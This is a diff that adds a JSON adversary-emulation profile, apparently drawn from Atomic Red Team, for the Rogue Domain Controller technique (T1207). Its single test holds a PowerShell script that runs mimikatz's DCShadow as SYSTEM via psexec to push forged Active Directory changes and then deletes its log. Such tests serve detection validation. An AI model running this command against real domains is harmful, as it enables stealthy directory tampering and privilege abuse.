@@ -1,0 +1,23 @@
+{
+  "profile_id": "profile_t1207",
+  "name": "T1207: Rogue Domain Controller",
+  "tactical_phase": "Host Validation",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1207.",
+  "technique_ids": [
+    "T1207"
+  ],
+  "chain_sequence": [
+    1
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1207",
+      "technique_name": "Rogue Domain Controller",
+      "name": "DCShadow (Active Directory)",
+      "auto_generated_guid": "0f4c5eb0-98a0-4496-9c3d-656b4f2bc8f6",
+      "executor": "powershell",
+      "command": "# starting fake DC server, as SYSTEM (required)\n$dc_output_file = \"PathToAtomicsFolder\\..\\ExternalPayloads\\art-T1207-mimikatz-DC.log\"\nRemove-Item $dc_output_file -ErrorAction Ignore\n$mimikatzParam =\"`\"log $dc_output_file`\" `\"lsadump::dcshadow /object:#{object} /attribute:#{attribute} /value:#{value}`\" `\"exit`\"\"\n$dc = Start-Process -FilePath cmd.exe -Verb Runas -ArgumentList \"/c '#{psexec_path}' /accepteula -d -s #{mimikatz_path} $mimikatzParam\"\n\n# wait for fake DC server to be ready...\nStart-Sleep -Seconds 5\n\n# server ready, so trigger replication (push) and wait until it finished\n& \"#{mimikatz_path}\" \"lsadump::dcshadow /push\" \"exit\"\n\nWrite-Host \"`nWaiting for fake DC server to return\"\nWait-Process $dc\n\nWrite-Host \"`nOutput from fake DC server:\"\nGet-Content $dc_output_file\nStart-Sleep 1 # wait a little until the file is not locked anymore so we can actually delete it\nRemove-Item $dc_output_file -ErrorAction Ignore\n\nWrite-Host \"End of DCShadow\"\n"
+    }
+  ]
+}
